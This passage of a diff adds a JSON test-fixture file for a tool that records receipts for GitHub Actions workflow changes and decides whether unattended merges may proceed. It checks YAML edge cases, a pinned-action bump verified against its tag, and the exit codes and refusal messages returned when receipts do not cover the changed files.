+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "N12",
+   "title": "a sequence that opens on the dash line of another sequence, in a file that gets a comment",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,3 +1,4 @@\n+# ci\n name: ci\n on: push\n env:",
+     "content": "# ci\nname: ci\non: push\nenv:\n  m:\n    - - a\n      - b\n    - - c\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "B1",
+   "title": "a comment added in a file with a flow list, a quoted cron, a block and a quoted run",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,4 +1,5 @@\n name: ci\n+# runs on pushes to main and every week\n on:\n   push:\n     branches: [main]",
+     "content": "name: ci\n# runs on pushes to main and every week\non:\n  push:\n    branches: [main]\n  schedule:\n    - cron: \"41 6 * * 2\"\npermissions:\n  contents: read\njobs:\n  test:\n    if: github.event.repository.visibility == 'public'\n    strategy:\n      matrix:\n        os: [ubuntu-latest, macos-latest]\n    runs-on: ${{ matrix.os }}\n    steps:\n      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n      - name: Say it\n        run: |\n          echo \"ok: $X\"\n          # a real comment of the script\n      - run: echo \"done\"\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "B2",
+   "title": "a leading document marker followed by one document",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,4 +1,5 @@\n ---\n+# ci\n name: ci\n on: push\n jobs:",
+     "content": "---\n# ci\nname: ci\non: push\njobs:\n  t:\n    steps:\n      - run: make\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "B3",
+   "title": "the same key in different mappings, and in two steps, is no duplicate",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,5 +1,6 @@\n name: ci\n on: push\n+# jobs\n jobs:\n   a:\n     name: first",
+     "content": "name: ci\non: push\n# jobs\njobs:\n  a:\n    name: first\n    steps:\n      - name: one\n        run: make\n      - name: two\n        run: lint\n  b:\n    name: second\n    steps:\n      - name: one\n        run: make\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "B4",
+   "title": "an em dash in an unchanged comment, in a file that gets a comment",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,5 +1,6 @@\n name: ci\n # a \u2014 b\n+# added\n on: push\n jobs:\n   t:",
+     "content": "name: ci\n# a \u2014 b\n# added\non: push\njobs:\n  t:\n    steps:\n      - run: make\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "B5",
+   "title": "the Dependabot bump of this repository's codeql workflow, two pins, as commit 25a84cd made it",
+   "files": [
+    {
+     "filename": ".github/workflows/codeql.yml",
+     "status": "modified",
+     "patch": "@@ -28,9 +28,9 @@\n         uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1  # v7\n \n       - name: Initialise\n-        uses: github/codeql-action/init@1bd86f2fdb4b86187fa4059f16f31a3202acc9ea  # v4.39.4\n+        uses: github/codeql-action/init@915412ff23e8b7659517e607487dbeae018f2934  # v4.39.5\n         with:\n           languages: python\n \n       - name: Analyse\n-        uses: github/codeql-action/analyze@1bd86f2fdb4b86187fa4059f16f31a3202acc9ea  # v4.39.4\n+        uses: github/codeql-action/analyze@915412ff23e8b7659517e607487dbeae018f2934  # v4.39.5",
+     "content": "---\nname: codeql\n\non:\n  workflow_dispatch:\n  push:\n    branches: [main]\n  pull_request:\n  schedule:\n    - cron: \"41 6 * * 2\"\n\npermissions:\n  contents: read\n\njobs:\n  analyze:\n    name: analyze python\n    runs-on: ubuntu-latest\n    # Code scanning on a private repository needs GitHub Advanced Security, so\n    # this would fail with a 403 until the repository is public. Skipping while\n    # private is honest; pretending to scan would not be.\n    if: github.event.repository.visibility == 'public'\n    permissions:\n      contents: read\n      security-events: write\n    steps:\n      - name: Checkout\n        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1  # v7\n\n      - name: Initialise\n        uses: github/codeql-action/init@915412ff23e8b7659517e607487dbeae018f2934  # v4.39.5\n        with:\n          languages: python\n\n      - name: Analyse\n        uses: github/codeql-action/analyze@915412ff23e8b7659517e607487dbeae018f2934  # v4.39.5\n"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "github/codeql-action",
+     "tag": "v4.39.5",
+     "ref": "refs/tags/v4.39.5",
+     "type": "commit",
+     "sha": "915412ff23e8b7659517e607487dbeae018f2934"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (4 changed line(s) in 1 workflow file(s), 2 pin(s) verified against their tags)"
+   }
+  }
+ ],
+ "merge": [
+  {
+   "id": "M1",
+   "title": "a workflow receipt merges a pin bump in an unattended run",
+   "in_run": true,
+   "kind": "workflow",
+   "files": [
+    ".github/workflows/ci.yml"
+   ],
+   "expect": {
+    "rc": 0
+   }
+  },
+  {
+   "id": "M2",
+   "title": "a workflow receipt does not merge a doc beside the pin bump, though a suite covers it",
+   "in_run": true,
+   "kind": "workflow",
+   "files": [
+    ".github/workflows/ci.yml",
+    "docs/a.md"
+   ],
+   "covers": {
+    "docs/a.md": "docs"
+   },
+   "expect": {
+    "rc": 3,
+    "first": "maintainer-merge: will not merge #7: docs/a.md is not a workflow file, and a workflow receipt proves only the workflow files."
+   }
+  },
+  {
+   "id": "M3",
+   "title": "a workflow receipt and a path no suite covers",
+   "in_run": true,
+   "kind": "workflow",
+   "files": [
+    ".github/workflows/ci.yml",
+    "notes/x.txt"
+   ],
+   "covers": {
+    "notes/x.txt": null
+   },
+   "expect": {
+    "rc": 3,
+    "first": "maintainer-merge: will not merge #7: notes/x.txt is not a workflow file, and a workflow receipt proves only the workflow files."
+   }
+  },
+  {
+   "id": "M4",
+   "title": "a workflow receipt and a production path",
+   "in_run": true,
+   "kind": "workflow",
+   "files": [
+    ".github/workflows/ci.yml",
+    "crates/x/src/lib.rs"
+   ],
+   "expect": {
+    "rc": 3,
+    "first": "maintainer-merge: will not merge #7: crates/x/src/lib.rs is not a workflow file, and a workflow receipt proves only the workflow files."
+   }
+  },
+  {
+   "id": "M5",
+   "title": "an observed receipt does not let an unattended run merge a workflow change",
+   "in_run": true,
+   "kind": "observed",
+   "files": [
+    ".github/workflows/ci.yml",
+    "crates/x/src/lib.rs"
+   ],
+   "expect": {
+    "rc": 3,
+    "first": "maintainer-merge: will not merge #7: it changes .github/workflows/ci.yml, a workflow file, and its receipt is 'observed', not 'workflow'."
+   }
+  },
+  {
+   "id": "M6",
+   "title": "an observed receipt still merges a workflow change for a person",
+   "in_run": false,
+   "kind": "observed",
+   "files": [
+    ".github/workflows/ci.yml",
+    "crates/x/src/lib.rs"
+   ],
+   "expect": {
+    "rc": 0
+   }
+  },
+  {
+   "id": "M7",
+   "title": "a workflow receipt for a pull request that changes no workflow file now",
+   "in_run": true,
+   "kind": "workflow",
+   "files": [
+    "docs/a.md"
+   ],
+   "covers": {
+    "docs/a.md": "docs"
+   },
+   "expect": {
+    "rc": 1,
+    "first": "maintainer-merge: the receipt for #7 is a workflow receipt, and #7 changes no file under .github/workflows/. It proves nothing about this diff."
+   }
+  },
+  {
+   "id": "M8",
+   "title": "a workflow receipt where PROD_GLOBS does not name the workflow file",
+   "in_run": true,
+   "kind": "workflow",
+   "files": [
+    ".github/workflows/ci.yml"
+   ],
+   "prod_globs": "crates/*/src/*",
+   "expect": {
+    "rc": 1,
+    "first": "maintainer-merge: PROD_GLOBS does not name .github/workflows/ci.yml, so a push after the workflow receipt could change it"
+   }
+  },
+  {
+   "id": "M9",
+   "title": "the changed files of the merge cannot be read",
+   "in_run": true,
+   "kind": "workflow",
+   "files": [
+    ".github/workflows/ci.yml"
+   ],
+   "files_fail": true,
+   "expect": {
+    "rc": 1,
+    "first": "maintainer-merge: #7: I could not read the changed files, so I cannot tell whether the"
+   }
+  },
+  {
+   "id": "M10",
+   "title": "the changed files of the merge come back short",
+   "in_run": true,
+   "kind": "workflow",
+   "files": [
+    ".github/workflows/ci.yml"
+   ],
+   "changed_files": 2,
+   "expect": {
+    "rc": 1,
+    "first": "maintainer-merge: the changed files of #7 came back incomplete (read 1, GitHub counts 2; it lists at most 3000), so I cannot tell which are workflow files. Refusing."
+   }
+  },
+  {
+   "id": "M11",
+   "title": "a dependency receipt is checked by verify-deps, not here",
+   "in_run": true,
+   "kind": "dependency",
+   "files": [
+    ".github/workflows/ci.yml"
+   ],
+   "expect": {
+    "rc": 0
+   }
+  },
+  {
+   "id": "M12",
+   "title": "an observed receipt in an unattended run with no workflow path merges as before",
+   "in_run": true,
+   "kind": "observed",
+   "files": [
+    "crates/x/src/lib.rs"
+   ],
+   "expect": {
+    "rc": 0
+   }
+  },
+  {
+   "id": "M13",
+   "title": "a workflow receipt and a .github file that is not a workflow",
+   "in_run": true,
+   "kind": "workflow",
+   "files": [
+    ".github/workflows/ci.yml",
+    ".github/dependabot.yml"
+   ],
+   "covers": {
+    ".github/dependabot.yml": "docs"
+   },
+   "expect": {
+    "rc": 3,
+    "first": "maintainer-merge: will not merge #7: .github/dependabot.yml is not a workflow file, and a workflow receipt proves only the workflow files."
+   }
+  },
+  {
+   "id": "M14",
+   "title": "a workflow receipt and a file under .github/workflows/ that is not a .yml or .yaml file",
+   "in_run": true,
+   "kind": "workflow",
+   "files": [
+    ".github/workflows/ci.yml",
+    ".github/workflows/run.sh"
+   ],
+   "covers": {
+    ".github/workflows/run.sh": "docs"
+   },
+   "expect": {
+    "rc": 3,
+    "first": "maintainer-merge: will not merge #7: .github/workflows/run.sh is not a workflow file, and a workflow receipt proves only the workflow files."
+   }
+  }
+ ]
+}
